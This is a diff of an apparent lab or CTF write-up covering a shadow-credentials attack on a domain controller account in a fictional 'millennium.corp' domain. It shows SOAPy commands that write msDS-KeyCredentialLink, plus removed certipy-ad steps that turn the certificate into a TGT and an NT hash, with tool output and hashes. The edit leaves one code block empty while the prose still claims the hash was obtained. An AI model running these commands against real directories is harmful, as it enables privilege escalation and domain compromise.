@@ -214,44 +214,30 @@ I now have the NT hash for this user
 ![931](Pasted%20image%2020261208183703.png)
 
 ```python
-❯❯❯ SOAPy millennium.corp/sully:@dc01.millennium.corp -nt '7824282ac1df535de6726dac2b68556e' --shadow-creds add --shadow-target 'DC01$'
+❯❯❯ SOAPy MILLENNIUM.CORP/sully@DC01.MILLENNIUM.CORP -k --shadow-creds add --shadow-target 'DC01$'
 [*] Searching for target account: DC01$
-[*] Connecting to dc01.millennium.corp for resource:Enumeration
+[*] Connecting to DC01.MILLENNIUM.CORP for resource:Enumeration
 [+] Target found: CN=DC01,OU=Domain Controllers,DC=MILLENNIUM,DC=CORP
 [*] Generating certificate...
 [+] Certificate generated
 [*] Generating KeyCredential...
-[+] KeyCredential generated with DeviceID: 9170ba20-d42e-9ddd-a11d-50bfc31447f8
-[*] Connecting to dc01.millennium.corp for resource:Enumeration
+[+] KeyCredential generated with DeviceID: 5fbf22cf-8db9-6a51-6410-ee317c29e5ca
+[*] Connecting to DC01.MILLENNIUM.CORP for resource:Enumeration
 [*] Updating msDS-KeyCredentialLink attribute...
-[*] Connecting to dc01.millennium.corp for resource:Resource
+[*] Connecting to DC01.MILLENNIUM.CORP for resource:Resource
 [+] Successfully updated msDS-KeyCredentialLink
-[*] No filename provided, using: K5daz9bQ
-[*] No password provided, using: TeA5SdT3Y1O8hNkornMI
+[*] No filename provided, using: xWQadi8A
+[*] No password provided, using: YjEkJ8MXCR91kr9FeyHa
 /home/kali/.local/share/pipx/venvs/soapy/lib/python3.14/site-packages/src/shadow_credentials.py:145: CryptographyDeprecationWarning: Parsed a serial number which wasn't positive (i.e., it was negative or zero), which is disallowed by RFC 5280. Loading this certificate will cause an exception in a future release of cryptography.
   cert_obj = x509.load_pem_x509_certificate(pem_cert_data, default_backend())
-[+] Saved PFX certificate: K5daz9bQ.pfx
-[+] PFX password: TeA5SdT3Y1O8hNkornMI
+[+] Saved PFX certificate: xWQadi8A.pfx
+[+] PFX password: YjEkJ8MXCR91kr9FeyHa
 ```
 
 Since i have GenericWrite i can do Shadow creds once again!
 
 ```python
-❯❯❯ certipy-ad auth -pfx K5daz9bQ.pfx -dc-ip 10.1.224.2 -username 'DC01$' -password 'TeA5SdT3Y1O8hNkornMI' -domain millennium.corp
-Certipy v5.1.0 - by Oliver Lyak (ly4k)
 
-/usr/lib/python3/dist-packages/certipy/lib/certificate.py:662: CryptographyDeprecationWarning: Parsed a serial number which wasn't positive (i.e., it was negative or zero), which is disallowed by RFC 5280. Loading this certificate will cause an exception in a future release of cryptography.
-  return pkcs12.load_key_and_certificates(pfx, password)[:-1]
-[*] Certificate identities:
-[*]     No identities found in this certificate
-[!] Could not find identity in the provided certificate
-[*] Using principal: 'dc01$@millennium.corp'
-[*] Trying to get TGT...
-[*] Got TGT
-[*] Saving credential cache to 'dc01.ccache'
-[*] Wrote credential cache to 'dc01.ccache'
-[*] Trying to retrieve NT hash for 'dc01$'
-[*] Got hash for 'dc01$@millennium.corp': aad3b435b51404eeaad3b435b51404ee:2608b492dbdf2163d00a7804c8aed4b7
 ```
 
 Now i have NT hash and a TGT for the `dc01$` account
